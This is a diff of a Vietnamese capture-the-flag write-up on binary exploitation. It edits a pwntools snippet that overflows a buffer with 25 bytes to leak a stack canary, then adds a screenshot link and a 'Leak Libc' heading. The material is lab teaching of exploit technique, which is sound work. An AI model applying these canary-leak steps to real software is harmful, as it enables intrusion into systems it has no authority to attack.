@@ -63,10 +63,15 @@ Khoảng cách từ buf đến canary là 24 bytes cộng thêm ghi đè null by
 - Script:
 
 ```py
-p.sendafter(b'>',b'A'*0x19)     #25 bytes
-p.recvuntil(b'A'*0x19)          #lấy giá trị sau 25 bytes A
+p.sendafter(b'>',b'A'*0x19)     #payload 25 bytes 'A'
+p.recvuntil(b'A'*0x19)          #lấy giá trị sau 25 bytes 'A'
 canary=u64(b'\x00'+p.recv(7))  
 log.info('canary: '+hex(canary))
 ```
 
+<img width="926" height="492" alt="image" src="https://github.com/user-attachments/assets/3a691a02-bb3a-40bb-843a-186d2c19e019" />
+
+Sau khi đã nối chuỗi đến canary xong thì đã leak được canary.
+
+## Leak Libc
 
